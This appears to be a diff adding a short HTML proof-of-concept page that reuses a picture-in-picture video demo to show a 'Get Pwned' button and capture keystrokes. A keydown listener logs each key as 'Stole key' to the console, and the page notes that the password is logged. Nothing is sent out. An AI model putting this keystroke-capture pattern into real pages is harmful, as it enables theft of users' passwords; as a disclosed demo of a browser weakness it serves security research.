@@ -1,0 +1,117 @@
+
+<script>
+
+
+window.addEventListener("load", startup, false);
+
+let count = 1;
+
+document.addEventListener("keydown", function(event) {
+	count += 1
+	console.log("Stole key", event.key)
+	elem = document.getElementById("video")
+	elem.src = `/assets/v${count}.mp4`
+});
+
+let video;
+let logs;
+
+function startup() {
+	video = document.getElementById("video");
+	logs = document.getElementById("logs");
+
+	if (document.pictureInPictureEnabled) {
+
+		document
+			.querySelector(".no-picture-in-picture")
+			.remove();
+
+		const togglePipButton = document.createElement("button");
+		togglePipButton.textContent = "Get Pwned";
+		togglePipButton.addEventListener("click", togglePictureInPicture, false);
+		togglePictureInPicture();
+
+		document
+			.getElementById("controlbar")
+			.appendChild(togglePipButton);
+	}
+}
+
+function togglePictureInPicture() {
+	if (document.pictureInPictureElement) {
+		document.exitPictureInPicture();
+	} else {
+		if (document.pictureInPictureEnabled) {
+			video.requestPictureInPicture({
+    width: 257,
+    height: 340,
+    disallowReturnToOpener: true,
+  })
+				.then(pictureInPictureWindow => {
+					pictureInPictureWindow.addEventListener("resize", onPictureInPictureResize, false);
+				});
+		}
+	}
+}
+
+function onPictureInPictureResize() {
+	const listItem = document.createElement("li");
+	listItem.textContent = `resize - ${Date.now()}`;
+
+	logs.appendChild(listItem);
+	setTimeout(() => logs.removeChild(listItem), 2000);
+};
+
+</script>
+
+
+<style>
+#contents {
+  width: 600px;
+  font:
+    14px "Open Sans",
+    sans-serif;
+}
+
+#credits {
+  padding: 0 0 10px 0;
+  font:
+    italic 10px "Open Sans",
+    sans-serif;
+}
+
+:picture-in-picture {
+  box-shadow: 0 0 0 5px red;
+}
+</style>
+
+
+
+
+
+
+
+<!doctype html>
+<html lang="en">
+  <head>
+    <title>Picture-in-Picture Example</title>
+    <script src="main.js"></script>
+    <link href="main.css" rel="stylesheet">
+  </head>
+  <body>
+    <div id="contents">
+      <p>Quick demo of poc</p>
+		Password is logged to console
+			<video style="display: none" src="v4.mp4" id="video" muted autoplay width="300"></video>
+
+
+      <div id="controlbar">
+				<p class="no-picture-in-picture">
+					Picture-in-Picture mode not available
+				<p>
+      </div>
+
+      <ul id="logs"></ul>
+    </div>
+  </body>
+</html>
